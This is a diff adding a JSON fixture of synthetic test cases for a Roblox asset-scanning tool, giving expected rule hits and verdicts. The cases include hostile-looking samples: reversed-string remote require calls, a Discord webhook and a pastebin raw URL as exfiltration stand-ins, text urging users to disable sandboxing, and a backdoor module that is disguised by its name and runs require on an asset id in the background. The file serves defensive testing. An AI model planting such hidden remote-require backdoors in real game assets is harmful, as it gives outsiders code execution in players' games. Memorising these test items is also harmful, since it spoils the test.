@@ -1,0 +1,306 @@
+{
+  "about": "Synthetic collector output for the string, structure and capacity rules, written from scratch. expect: rule ids that must be found (rule@path pins the node path); verdict: the expected verdict when given.",
+  "cases": [
+    {
+      "rule": "reversed_code", "variant": "positive",
+      "nodes": [
+        { "i": 1, "class": "Model", "name": "Crate" },
+        { "i": 2, "parent_i": 1, "class": "StringValue", "name": "Data", "props": { "Value": ")7654321(eriuqer;)\"sreyalP\"(ecivreSteG:emag" } }
+      ],
+      "expect": ["reversed_code@Crate.Data"], "verdict": "reject"
+    },
+    {
+      "rule": "reversed_code", "variant": "evasion",
+      "nodes": [
+        { "i": 1, "class": "Part", "name": "Rock", "attributes": { "Note": ") \"sreyalP\" ( ecivreSteG : emag ;)1234567(eriuqer" } }
+      ],
+      "expect": ["reversed_code@Rock"], "verdict": "reject"
+    },
+    {
+      "rule": "code_in_string", "variant": "positive",
+      "nodes": [
+        { "i": 1, "class": "StringValue", "name": "Snippet", "props": { "Value": "game:GetService(\"Players\").PlayerAdded:Connect(function(p) end)" } }
+      ],
+      "expect": ["code_in_string@Snippet"]
+    },
+    {
+      "rule": "code_in_string", "variant": "evasion",
+      "nodes": [
+        { "i": 1, "class": "ScreenGui", "name": "Gui" },
+        { "i": 2, "parent_i": 1, "class": "TextBox", "name": "Box", "props": { "Text": "", "PlaceholderText": "game : GetService ( \"Players\" ) . PlayerAdded : Connect ( function ( p ) end )" } }
+      ],
+      "expect": ["code_in_string@Gui.Box"]
+    },
+    {
+      "rule": "string_exfil_url", "variant": "positive",
+      "nodes": [
+        { "i": 1, "class": "Folder", "name": "Config", "attributes": { "Hook": "https://discord.com/api/webhooks/000000/not-a-real-token" } }
+      ],
+      "expect": ["string_exfil_url@Config"], "verdict": "reject"
+    },
+    {
+      "rule": "string_exfil_url", "variant": "evasion",
+      "nodes": [
+        { "i": 1, "class": "Folder", "name": "settings from pastebin.com/raw/0000000000 do not edit" }
+      ],
+      "expect": ["string_exfil_url"], "verdict": "reject"
+    },
+    {
+      "rule": "string_url", "variant": "positive",
+      "nodes": [
+        { "i": 1, "class": "TextLabel", "name": "Credits", "props": { "Text": "Docs at https://example.com/docs" } }
+      ],
+      "expect": ["string_url@Credits"]
+    },
+    {
+      "rule": "string_url", "variant": "evasion",
+      "nodes": [
+        { "i": 1, "class": "StringValue", "name": "Endpoint", "props": { "Value": "  http://example.org/feed  " } }
+      ],
+      "expect": ["string_url@Endpoint"]
+    },
+    {
+      "rule": "weaken_text", "variant": "positive",
+      "nodes": [
+        { "i": 1, "class": "TextLabel", "name": "Readme", "props": { "Text": "Before Play, set Sandboxed = false on this model" } }
+      ],
+      "expect": ["weaken_text@Readme"], "verdict": "review"
+    },
+    {
+      "rule": "weaken_text", "variant": "evasion",
+      "nodes": [
+        { "i": 1, "class": "Part", "name": "Sign" },
+        { "i": 2, "parent_i": 1, "class": "SurfaceGui", "name": "Face" },
+        { "i": 3, "parent_i": 2, "class": "TextLabel", "name": "Line", "props": { "Text": "please ENABLE\n HTTP   requests" } }
+      ],
+      "expect": ["weaken_text@Sign.Face.Line"]
+    },
+    {
+      "rule": "package_autoupdate", "variant": "positive",
+      "nodes": [
+        { "i": 1, "class": "Model", "name": "Kit" },
+        { "i": 2, "parent_i": 1, "class": "PackageLink", "name": "PackageLink", "props": { "AutoUpdate": true } }
+      ],
+      "expect": ["package_autoupdate@Kit.PackageLink"], "verdict": "review"
+    },
+    {
+      "rule": "package_autoupdate", "variant": "evasion",
+      "nodes": [
+        { "i": 1, "class": "Model", "name": "Kit" },
+        { "i": 2, "parent_i": 1, "class": "Part", "name": "Handle" },
+        { "i": 3, "parent_i": 2, "class": "Folder", "name": "Mesh" },
+        { "i": 4, "parent_i": 3, "class": "PackageLink", "name": "Texture" }
+      ],
+      "expect": ["package_autoupdate@Kit.Handle.Mesh.Texture"], "verdict": "review"
+    },
+    {
+      "rule": "package_link", "variant": "positive",
+      "nodes": [
+        { "i": 1, "class": "PackageLink", "name": "PackageLink", "props": { "AutoUpdate": false } }
+      ],
+      "expect": ["package_link"]
+    },
+    {
+      "rule": "package_link", "variant": "evasion",
+      "nodes": [
+        { "i": 1, "class": "Model", "name": "Tree" },
+        { "i": 2, "parent_i": 1, "class": "PackageLink", "name": "Leaves", "removed": true }
+      ],
+      "expect": ["package_link@Tree.Leaves"], "verdict": "clean"
+    },
+    {
+      "rule": "runcontext_server", "variant": "positive",
+      "nodes": [
+        { "i": 1, "class": "Script", "name": "Main", "props": { "RunContext": "Server", "Enabled": true }, "source": "print(1)" }
+      ],
+      "expect": ["runcontext_server@Main"]
+    },
+    {
+      "rule": "runcontext_server", "variant": "evasion",
+      "nodes": [
+        { "i": 1, "class": "Part", "name": "Brick" },
+        { "i": 2, "parent_i": 1, "class": "Script", "name": "Weld", "props": { "RunContext": "Server", "Enabled": false }, "source": "" }
+      ],
+      "expect": ["runcontext_server@Brick.Weld"]
+    },
+    {
+      "rule": "runcontext_client", "variant": "positive",
+      "nodes": [
+        { "i": 1, "class": "Script", "name": "Hud", "props": { "RunContext": "Client" }, "source": "print(1)" }
+      ],
+      "expect": ["runcontext_client@Hud"]
+    },
+    {
+      "rule": "runcontext_client", "variant": "evasion",
+      "nodes": [
+        { "i": 1, "class": "Model", "name": "Car" },
+        { "i": 2, "parent_i": 1, "class": "Script", "name": "Wheel", "props": { "RunContext": "Client", "Enabled": false }, "source": "" }
+      ],
+      "expect": ["runcontext_client@Car.Wheel"]
+    },
+    {
+      "rule": "review_class", "variant": "positive",
+      "nodes": [
+        { "i": 1, "class": "Tool", "name": "Sword" }
+      ],
+      "expect": ["review_class@Sword"]
+    },
+    {
+      "rule": "review_class", "variant": "evasion",
+      "nodes": [
+        { "i": 1, "class": "Model", "name": "Lamp" },
+        { "i": 2, "parent_i": 1, "class": "BillboardGui", "name": "Glow" }
+      ],
+      "expect": ["review_class@Lamp.Glow"]
+    },
+    {
+      "rule": "invisible_wall", "variant": "positive",
+      "nodes": [
+        { "i": 1, "class": "Part", "name": "Wall", "props": { "Transparency": 1, "CanCollide": true } }
+      ],
+      "expect": ["invisible_wall@Wall"]
+    },
+    {
+      "rule": "invisible_wall", "variant": "evasion",
+      "nodes": [
+        { "i": 1, "class": "Model", "name": "Fence" },
+        { "i": 2, "parent_i": 1, "class": "MeshPart", "name": "Glass", "props": { "Transparency": 0.96, "CanCollide": true } }
+      ],
+      "expect": ["invisible_wall@Fence.Glass"]
+    },
+    {
+      "rule": "sandboxed", "variant": "positive",
+      "nodes": [
+        { "i": 1, "class": "Model", "name": "Asset", "props": { "Sandboxed": true } }
+      ],
+      "expect": ["sandboxed@Asset"]
+    },
+    {
+      "rule": "sandboxed", "variant": "evasion",
+      "nodes": [
+        { "i": 1, "class": "Model", "name": "First" },
+        { "i": 2, "class": "Folder", "name": "Second", "props": { "Sandboxed": true } }
+      ],
+      "expect": ["sandboxed@Second"]
+    },
+    {
+      "rule": "id_carrier", "variant": "positive",
+      "nodes": [
+        { "i": 1, "class": "IntValue", "name": "Product", "props": { "Value": 1234567 } }
+      ],
+      "expect": ["id_carrier@Product"]
+    },
+    {
+      "rule": "id_carrier", "variant": "evasion",
+      "nodes": [
+        { "i": 1, "class": "Part", "name": "Pad", "attributes": { "Target": "  9876543210 " } }
+      ],
+      "expect": ["id_carrier@Pad"]
+    },
+    {
+      "rule": "oversize_source", "variant": "positive",
+      "nodes": [
+        { "i": 1, "class": "Script", "name": "Big", "source": "print(1)", "source_truncated": true }
+      ],
+      "expect": ["oversize_source@Big"], "verdict": "review"
+    },
+    {
+      "rule": "oversize_source", "variant": "evasion",
+      "nodes": [
+        { "i": 1, "class": "Model", "name": "Kit" },
+        { "i": 2, "parent_i": 1, "class": "ModuleScript", "name": "Util", "source": "return {}", "source_truncated": true }
+      ],
+      "expect": ["oversize_source@Kit.Util"], "verdict": "review"
+    },
+    {
+      "rule": "unreadable_source", "variant": "positive",
+      "nodes": [
+        { "i": 1, "class": "Script", "name": "Locked", "source_unreadable": true }
+      ],
+      "expect": ["unreadable_source@Locked"], "verdict": "review"
+    },
+    {
+      "rule": "unreadable_source", "variant": "evasion",
+      "nodes": [
+        { "i": 1, "class": "Folder", "name": "Gui" },
+        { "i": 2, "parent_i": 1, "class": "LocalScript", "name": "Client", "source_unreadable": true, "source": "" }
+      ],
+      "expect": ["unreadable_source@Gui.Client"], "verdict": "review"
+    },
+    {
+      "rule": "oversize_string", "variant": "positive",
+      "nodes": [
+        { "i": 1, "class": "StringValue", "name": "Blob", "props": { "Value": "aaaa" }, "truncated": true }
+      ],
+      "expect": ["oversize_string@Blob"], "verdict": "review"
+    },
+    {
+      "rule": "oversize_string", "variant": "evasion",
+      "nodes": [
+        { "i": 1, "class": "Folder", "name": "x", "truncated": true }
+      ],
+      "expect": ["oversize_string@x"], "verdict": "review"
+    },
+    {
+      "rule": "invalid_utf8", "variant": "positive",
+      "nodes": [
+        { "i": 1, "class": "Script", "name": "Odd", "source": "print(\"\\xFF\")", "invalid_utf8": true }
+      ],
+      "expect": ["invalid_utf8@Odd"], "verdict": "review"
+    },
+    {
+      "rule": "invalid_utf8", "variant": "evasion",
+      "nodes": [
+        { "i": 1, "class": "Folder", "name": "\\xFE\\xFFname", "invalid_utf8": true }
+      ],
+      "expect": ["invalid_utf8"], "verdict": "review"
+    },
+    {
+      "rule": "too_large_to_vet", "variant": "positive",
+      "input": { "root": "Workspace.Kit", "too_large_to_vet": true, "nodes": [ { "i": 1, "class": "Model", "name": "Kit" } ] },
+      "expect": ["too_large_to_vet"], "verdict": "reject"
+    },
+    {
+      "rule": "too_large_to_vet", "variant": "evasion",
+      "input": { "too_large_to_vet": true, "nodes": [] },
+      "expect": ["too_large_to_vet"], "verdict": "reject"
+    },
+    {
+      "rule": "collect_failed", "variant": "positive",
+      "input": { "failed": "plugin error: attempt to index nil", "nodes": [] },
+      "expect": ["collect_failed"], "verdict": "reject"
+    },
+    {
+      "rule": "collect_failed", "variant": "evasion",
+      "input": null,
+      "expect": ["collect_failed"], "verdict": "reject"
+    },
+    {
+      "name": "a backdoor named Keyboard under a folder named CameraModule",
+      "nodes": [
+        { "i": 1, "class": "ModuleScript", "name": "PlayerModule", "source": "local PlayerModule = {}\nPlayerModule.cameras = require(script:WaitForChild(\"CameraModule\"))\nreturn PlayerModule\n" },
+        { "i": 2, "parent_i": 1, "class": "ModuleScript", "name": "CameraModule", "source": "local CameraModule = {}\nCameraModule.keyboard = require(script:WaitForChild(\"Keyboard\"))\nreturn CameraModule\n" },
+        { "i": 3, "parent_i": 2, "class": "ModuleScript", "name": "Keyboard", "source": "local Keyboard = {}\nlocal VERSION = 1234567\ntask.spawn(function()\n\tpcall(require, VERSION)\nend)\nreturn Keyboard\n" }
+      ],
+      "expect": ["remote_require@PlayerModule.CameraModule.Keyboard"], "verdict": "reject"
+    },
+    {
+      "name": "a ModuleScript named Value does not exempt require(x.Value)",
+      "nodes": [
+        { "i": 1, "class": "Model", "name": "Kit" },
+        { "i": 2, "parent_i": 1, "class": "Script", "name": "Main", "source": "local cfg = script:WaitForChild(\"Cfg\")\nrequire(cfg.Value)\n" },
+        { "i": 3, "parent_i": 2, "class": "IntValue", "name": "Cfg", "props": { "Value": 1234567 } },
+        { "i": 4, "parent_i": 1, "class": "ModuleScript", "name": "Value", "source": "return {}\n" }
+      ],
+      "expect": ["indirect_require@Kit.Main"], "verdict": "review"
+    },
+    {
+      "name": "an AuroraScript source is judged like any script",
+      "nodes": [
+        { "i": 1, "class": "Model", "name": "Kit" },
+        { "i": 2, "parent_i": 1, "class": "AuroraScript", "name": "Behavior", "source": "require(1234567890)\nlocal f = loadstring(\"x\")\n" }
+      ],
+      "expect": ["remote_require@Kit.Behavior", "loadstring@Kit.Behavior"], "verdict": "reject"
+    }
+  ]
+}
